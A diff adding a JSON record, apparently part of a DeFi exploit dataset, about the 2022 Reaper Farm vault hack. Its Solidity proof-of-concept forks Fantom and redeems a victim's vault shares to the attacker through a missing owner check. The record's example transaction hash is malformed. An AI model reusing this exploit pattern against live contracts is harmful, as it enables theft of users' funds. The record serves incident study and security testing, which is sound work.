@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20220801_reaper_farm",
+  "slug": "reaperfarm_swc103accesscon",
+  "vuln_type": "SWC-103-Access-Control",
+  "protocol_name": "Reaper Farm",
+  "attack_date": "2022-08-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Reaper Farm - Business Logic Flaw : Lack of access control mechanism - Lost: Multiple ERC-20 Tokens (~1.7M US$) - Lost: Multiple ERC-20 Tokens (~1.7M US$)",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~1.7M US$\n// Attacker : 0x5636e55e4a72299a0f194c001841e2ce75bb527a (ReaperFarm Exploiter 1 - who trigger the exploit)\n// Attacker : 0x2c177d20b1b1d68cc85d3215904a7bb6629ca954 (ReaperFarm Exploiter 2 - who receive the fund)\n// AttackContract : 0x8162a5e187128565ace634e76fdd083cb04d0145\n// VulnerableContract : https://ftmscan.com/address/0xcdA5deA176F2dF95082f4daDb96255Bdb2bc7C7D#code#F1#L324 (rfUSDC)\n\n// @Info\n// Example Tx in this reproduce : https://ftmscan.com/tx/0xc92ls9f3b9312ff26be0adb1c3ff832dbdafdcbcaad33d002744effd515e53c9d5\n// Owner 1 : 0x59cb9f088806e511157a6c92b293e5574531022a\n// Owner 2 : 0xc010adc2c28a66fbb2107993bf6ede264eca8e54\n// Owner 3 : 0x37eedb7ac276bd6c894e81b8937b0b0bab154e22\n// Owner 4 : 0x8034aaff3980487a49ca69341d444fcc000088af\n// Owner 5 : 0x9e6affa8a14174ca4e931a2d6b7056c41b9beeb6\n\n// @Analysis\n// Official post-mortem : https://twitter.com/Reaper_Farm/status/1554500909740302337\n// Beosin : https://twitter.com/BeosinAlert/status/1554476940593340421\n\ncontract Attacker is Test {\n    CheatCodes constant cheat = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n    IReaperVaultV2 constant ReaperVault = IReaperVaultV2(0xcdA5deA176F2dF95082f4daDb96255Bdb2bc7C7D);\n    IERC20 constant USDC = IERC20(0x04068DA6C83AFCFA0e13ba15A6696662335D5B75);\n\n    function setUp() public {\n        console.log(\"This is a simple PoC that shows how attacker abuse the ReaperVaultV2 contract\");\n        cheat.createSelectFork(\"fantom\", 44_045_899);\n        cheat.label(address(ReaperVault), \"ReaperVault\");\n        cheat.label(address(USDC), \"USDC\");\n    }\n\n    function testExploit() public {\n        address victim = 0x59cb9F088806E511157A6c92B293E5574531022A;\n        emit log_named_decimal_uint(\"Victim ReaperUSDCVault balance\", ReaperVault.balanceOf(victim), 6);\n        emit log_named_decimal_uint(\"Attacker USDC balance\", USDC.balanceOf(address(this)), 6);\n\n        console.log(\"Exploit...\");\n        uint256 victim_bal = ReaperVault.balanceOf(victim);\n        ReaperVault.redeem(victim_bal, address(this), victim);\n\n        emit log_named_decimal_uint(\"Victim ReaperUSDCVault balance\", ReaperVault.balanceOf(victim), 6);\n        emit log_named_decimal_uint(\"Attacker USDC balance\", USDC.balanceOf(address(this)), 6);\n    }\n}\n\ninterface IReaperVaultV2 {\n    function balanceOf(\n        address owner\n    ) external view returns (uint256);\n    function redeem(uint256 shares, address receiver, address owner) external returns (uint256 assets);\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2022-08/ReaperFarm_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "Multiple ERC-20 Tokens (~1.7M US$)"
+  }
+}
